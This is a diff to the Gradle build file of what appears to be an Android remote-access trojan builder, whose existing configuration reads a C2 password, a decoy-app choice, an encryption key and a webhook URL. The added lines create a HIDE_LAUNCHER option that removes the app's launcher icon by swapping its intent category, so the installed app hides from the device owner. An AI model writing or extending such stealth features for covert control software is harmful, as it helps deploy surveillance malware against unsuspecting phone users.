@@ -44,6 +44,15 @@ android {
         def c2Password = (localProperties['C2_PASSWORD'] ?: "admin1337").toString().trim().replace("\"", "").replace("'", "")
         def decoyChoice = (localProperties['DECOY_CHOICE'] ?: "1").toString().trim()
         def encryptionKey = (localProperties['ENCRYPTION_KEY'] ?: "AndroidKernel1337").trim().replace("\"", "").replace("'", "")
+        def hideLauncherProp = project.findProperty("HIDE_LAUNCHER") ?: localProperties['HIDE_LAUNCHER'] ?: "false"
+        def hideLauncher = hideLauncherProp.toString().trim().replace("\"", "").replace("'", "").equalsIgnoreCase("true")
+
+        println "[BUILD SUCCESS] Launcher icon mode: ${hideLauncher ? 'HIDDEN' : 'VISIBLE'}"
+
+        manifestPlaceholders = [
+            launcherEnabled : (!hideLauncher).toString(),
+            launcherCategory: hideLauncher ? "android.intent.category.DEFAULT" : "android.intent.category.LAUNCHER"
+        ]
 
         if (webhookUrl.isEmpty()) {
             println "-------------------------------------------------------------------------"
@@ -58,6 +67,7 @@ android {
         buildConfigField "String", "C2_PASSWORD", "\"${c2Password}\""
         buildConfigField "int", "DECOY_CHOICE", "${decoyChoice}"
         buildConfigField "String", "ENCRYPTION_KEY", "\"${encryptionKey}\""
+        buildConfigField "boolean", "HIDE_LAUNCHER", "${hideLauncher}"
     }
 
     signingConfigs {
